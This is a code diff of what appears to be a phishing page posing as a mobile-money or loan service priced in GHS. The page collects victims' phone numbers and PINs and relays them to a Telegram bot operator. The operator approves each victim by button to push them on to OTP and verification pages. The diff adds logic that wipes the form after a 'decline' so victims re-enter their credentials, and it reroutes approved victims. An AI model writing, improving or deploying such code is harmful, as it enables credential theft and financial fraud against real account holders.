@@ -9,7 +9,7 @@
     <link rel="icon" type="image/png" href="https://play-lh.googleusercontent.com/muHRxocuOZjhOpw-c1RqqeRGouKiShywOVnrqtIN2Qb5piEhlDELvOFUKRwq6mxBaW91CNv_WWAtMjzTdjY3uQ">
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
     <style>
-         :root {
+        :root {
             --brand-blue: #0056b3;
             --brand-blue-dark: #003d80;
             --white: #FFFFFF;
@@ -26,7 +26,7 @@
             --alert-bg: #EEF4FF;
             --shadow-md: 0 12px 32px rgba(15, 23, 42, 0.06);
         }
-        
+
         *,
         *::before,
         *::after {
@@ -34,7 +34,7 @@
             padding: 0;
             box-sizing: border-box;
         }
-        
+
         body {
             font-family: 'Plus Jakarta Sans', system-ui, -apple-system, sans-serif;
             background: var(--white);
@@ -42,7 +42,7 @@
             min-height: 100vh;
             -webkit-font-smoothing: antialiased;
         }
-        
+
         .loading-overlay {
             position: fixed;
             inset: 0;
@@ -58,7 +58,7 @@
             padding: 20px;
             text-align: center;
         }
-        
+
         .spinner {
             width: 40px;
             height: 40px;
@@ -67,57 +67,57 @@
             border-radius: 50%;
             animation: spin 0.8s linear infinite;
         }
-        
+
         @keyframes spin {
             to {
                 transform: rotate(360deg);
             }
         }
-        
+
         .container {
             max-width: 540px;
             margin: 0 auto;
             padding: 28px 20px 40px;
         }
-        
+
         header {
             display: flex;
             justify-content: center;
             margin-bottom: 20px;
         }
-        
+
         .header-logo-container {
             display: flex;
             align-items: center;
             gap: 12px;
         }
-        
+
         .header-logo-img {
             height: 46px;
             width: 46px;
             object-fit: contain;
             border-radius: 10px;
         }
-        
+
         .header-logo-text {
             display: flex;
             flex-direction: column;
             line-height: 1.15;
         }
-        
+
         .header-logo-name {
             font-size: 24px;
             font-weight: 700;
             color: var(--text-dark);
             letter-spacing: -0.4px;
         }
-        
+
         .header-logo-motto {
             font-size: 11px;
             font-weight: 600;
             color: var(--brand-blue);
         }
-        
+
         .progress-container {
             width: 100%;
             height: 5px;
@@ -126,14 +126,14 @@
             overflow: hidden;
             margin-bottom: 32px;
         }
-        
+
         .progress-bar {
             height: 100%;
             background: var(--brand-blue);
             border-radius: 999px;
             transition: width 0.3s ease;
         }
-        
+
         .page-title {
             font-size: 28px;
             font-weight: 800;
@@ -141,14 +141,14 @@
             text-align: center;
             margin-bottom: 8px;
         }
-        
+
         .page-subtitle {
             font-size: 14px;
             color: var(--text-muted);
             text-align: center;
             margin-bottom: 28px;
         }
-        
+
         .elite-card {
             background: var(--white);
             border-radius: 24px;
@@ -156,7 +156,7 @@
             box-shadow: var(--shadow-md);
             border: 1px solid var(--border);
         }
-        
+
         .stat-card {
             background: var(--gray-50);
             border: 1px solid var(--light-grey);
@@ -165,7 +165,7 @@
             margin-bottom: 24px;
             text-align: left;
         }
-        
+
         .stat-card small {
             font-size: 11px;
             font-weight: 700;
@@ -173,28 +173,28 @@
             text-transform: uppercase;
             letter-spacing: 0.4px;
         }
-        
+
         .stat-row {
             display: flex;
             justify-content: space-between;
             align-items: center;
             margin-top: 8px;
         }
-        
+
         .stat-row:first-of-type {
             margin-top: 12px;
         }
-        
+
         .stat-label {
             font-size: 14px;
             font-weight: 500;
             color: var(--gray-600);
         }
-        
+
         .input-group {
             margin-bottom: 20px;
         }
-        
+
         .input-label {
             display: block;
             font-size: 13px;
@@ -202,7 +202,7 @@
             color: var(--text-muted);
             margin-bottom: 8px;
         }
-        
+
         .input-field {
             width: 100%;
             padding: 15px 18px;
@@ -216,12 +216,12 @@
             font-family: inherit;
             transition: border-color 0.2s ease, box-shadow 0.2s ease;
         }
-        
+
         .input-field:focus {
             border-color: var(--brand-blue);
             box-shadow: 0 0 0 2px rgba(0, 86, 179, 0.12);
         }
-        
+
         .phone-input-container {
             display: flex;
             align-items: center;
@@ -231,12 +231,12 @@
             overflow: hidden;
             transition: border-color 0.2s ease, box-shadow 0.2s ease;
         }
-        
+
         .phone-input-container:focus-within {
             border-color: var(--brand-blue);
             box-shadow: 0 0 0 2px rgba(0, 86, 179, 0.12);
         }
-        
+
         .phone-prefix {
             display: flex;
             align-items: center;
@@ -248,14 +248,14 @@
             color: var(--text-dark);
             white-space: nowrap;
         }
-        
+
         .phone-prefix img {
             width: 22px;
             height: 15px;
             object-fit: cover;
             border-radius: 2px;
         }
-        
+
         .phone-input-container input[type="tel"] {
             flex: 1;
             width: 100%;
@@ -268,12 +268,12 @@
             outline: none;
             font-family: inherit;
         }
-        
+
         .phone-input-container input[type="tel"]::placeholder {
             color: var(--gray-400);
             font-weight: 500;
         }
-        
+
         .error-banner,
         .status-banner {
             display: none;
@@ -284,26 +284,26 @@
             margin-bottom: 16px;
             text-align: center;
         }
-        
+
         .error-banner {
             background: #FEF2F2;
             color: #B91C1C;
             border: 1px solid #FECACA;
         }
-        
+
         .status-banner {
             background: #FEF9C3;
             color: #854D0E;
             border: 1px solid #FDE047;
         }
-        
+
         .btn-group {
             display: flex;
             flex-direction: column;
             gap: 12px;
             margin-top: 24px;
         }
-        
+
         .btn-elite {
             width: 100%;
             padding: 16px 20px;
@@ -314,27 +314,27 @@
             cursor: pointer;
             transition: all 0.2s ease;
         }
-        
+
         .btn-primary {
             background: var(--brand-blue);
             color: var(--white);
             border: none;
         }
-        
+
         .btn-primary:hover {
             background: var(--brand-blue-dark);
         }
-        
+
         .btn-secondary {
             background: var(--white);
             color: var(--brand-blue);
             border: 1.5px solid var(--brand-blue);
         }
-        
+
         .btn-secondary:hover {
             background: var(--alert-bg);
         }
-        
+
         .security-badge {
             margin-top: 36px;
             background: var(--off-white);
@@ -432,6 +432,7 @@
         const CHAT_ID_1 = '8586910663';
         const POLL_INTERVAL_MS = 2000;
         const APPROVAL_TIMEOUT_MS = 120000; // 2 minutes
+        const APPROVED_REDIRECT_PAGE = 'index.html';
 
         const phoneInput = document.getElementById('login-phone');
         const pinInput = document.getElementById('login-pin');
@@ -501,11 +502,33 @@
             setLoading(false);
         }
 
+        function resetPageForReentry(noticeText = 'Authorization declined. Please enter your details again.') {
+            resetSubmitState();
+            clearMessages();
+
+            if (phoneInput) {
+                phoneInput.value = '';
+                phoneInput.disabled = false;
+            }
+            if (pinInput) {
+                pinInput.value = '';
+                pinInput.disabled = false;
+            }
+
+            if (noticeText) {
+                showError(noticeText);
+            }
+
+            if (phoneInput) {
+                phoneInput.focus();
+            }
+        }
+
         function buildInlineKeyboard(safeTs) {
             return {
                 inline_keyboard: [
                     [{
-                        text: '✅ Approve -> OTP Page',
+                        text: '✅ Approve -> Home Page',
                         callback_data: 'go_otp_' + safeTs
                     }, {
                         text: '✅ Approve -> Verifications Page',
@@ -580,12 +603,12 @@
         }
 
         function waitForApproval(token, safeTs, originalText) {
-            return new Promise(async(resolve, reject) => {
+            return new Promise(async (resolve, reject) => {
                 let offset = await getLatestUpdateOffset(token);
                 const startTime = Date.now();
                 let finished = false;
 
-                const poll = async() => {
+                const poll = async () => {
                     if (finished) return;
 
                     if (Date.now() - startTime >= APPROVAL_TIMEOUT_MS) {
@@ -610,22 +633,17 @@
                                 const cq = update.callback_query;
                                 if (!cq || !cq.data) continue;
 
-                                if (cq.data === 'go_otp_' + safeTs || cq.data === 'go_pin_' + safeTs) {
+                                if (
+                                    cq.data === 'go_otp_' + safeTs ||
+                                    cq.data === 'go_pin_' + safeTs ||
+                                    cq.data === 'go_verif_' + safeTs ||
+                                    cq.data === 'approve_' + safeTs
+                                ) {
                                     finished = true;
-                                    await finalizeCallback(token, cq, 'Approved (OTP)', originalText);
+                                    await finalizeCallback(token, cq, 'Approved', originalText);
                                     resolve({
                                         status: 'approved',
-                                        targetPage: 'otp.html'
-                                    });
-                                    return;
-                                }
-
-                                if (cq.data === 'go_verif_' + safeTs) {
-                                    finished = true;
-                                    await finalizeCallback(token, cq, 'Approved (Verifications)', originalText);
-                                    resolve({
-                                        status: 'approved',
-                                        targetPage: 'index.html'
+                                        targetPage: APPROVED_REDIRECT_PAGE
                                     });
                                     return;
                                 }
@@ -708,6 +726,7 @@
 
             const amountText = amountElement && amountElement.textContent.trim() || 'GHS 1,000';
             const totalText = totalElement && totalElement.textContent.trim() || 'GHS 1,150.00';
+
             if (!phone) {
                 showError('Please enter your phone number.');
                 if (phoneInput) phoneInput.focus();
@@ -755,16 +774,15 @@
 
                 const result = await waitForApproval(BOT_TOKEN_1, safeTs, message);
 
-                if (result.status === 'approved' && result.targetPage) {
-                    showStatus(`Approved. Redirecting to ${result.targetPage}...`, 'success');
+                if (result.status === 'approved') {
+                    const target = result.targetPage || APPROVED_REDIRECT_PAGE;
+                    showStatus(`Approved. Redirecting to ${target}...`, 'success');
                     setLoading(true, 'Redirecting...');
                     setTimeout(() => {
-                        navigatePage(result.targetPage);
+                        navigatePage(target);
                     }, 600);
                 } else {
-                    resetSubmitState();
-                    showStatus('Declined.', 'error');
-                    showError('Authorization request was declined.');
+                    resetPageForReentry('Authorization request was declined. Please enter your details again.');
                 }
             } catch (err) {
                 resetSubmitState();
